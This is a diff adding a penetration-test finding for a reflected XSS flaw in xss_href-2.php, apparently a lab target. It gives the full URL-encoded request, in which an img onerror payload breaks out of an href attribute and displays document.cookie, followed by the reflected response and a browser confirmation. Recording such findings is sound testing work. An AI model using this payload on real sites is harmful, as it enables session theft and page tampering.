@@ -1,0 +1,16 @@
+V3: Reflected XSS (HREF attribute), xss_href-2.php
+
+REQUEST
+GET /xss_href-2.php?name=x%3E%3Cimg%20src%3Dx%20onerror%3D%22document.body.insertAdjacentHTML%28%27afterbegin%27%2C%27%3Cdiv%20style%3Dbackground%3A%23b00020%3Bcolor%3A%23fff%3Bfont%3Abold%2018px%20monospace%3Bpadding%3A12px%3EV3%20executed%20on%20%27%2Blocation.host%2B%27%20%7C%20document.cookie%20%3D%20%27%2Bdocument.cookie%2B%27%3C/div%3E%27%29%22%3E&action=vote
+
+RESPONSE
+HTTP 200
+X-Powered-By: PHP/5.5.9-1ubuntu4.14
+Content-Type: text/html
+
+RESPONSE EXCERPT
+<td align="center"> <a href=xss_href-3.php?movie=1&name=x><img src=x onerror="document.body.insertAdjacentHTML('afterbegin','<div style=background:#b00020;color:#fff;font:bold 18px monospace;padding:12px>V3 executed on '+location.host+' | document.cookie = '+document.cookie+'</div>')">&action=vote>Vote</a></td>
+<td align="center"> <a href=xss_href-3.php?movie=10&name=x><img src=x onerror="document.body.insertAdjacentHTML('afterbegin','<div style=background:#b00020;color:#fff;font:bold 18px monospace;padding:12px>V3 executed on '+location.host+' | document.cookie = '+document.cookie+'</div>')">&action=vote>Vote</a></td>
+
+BROWSER
+banner injected: True
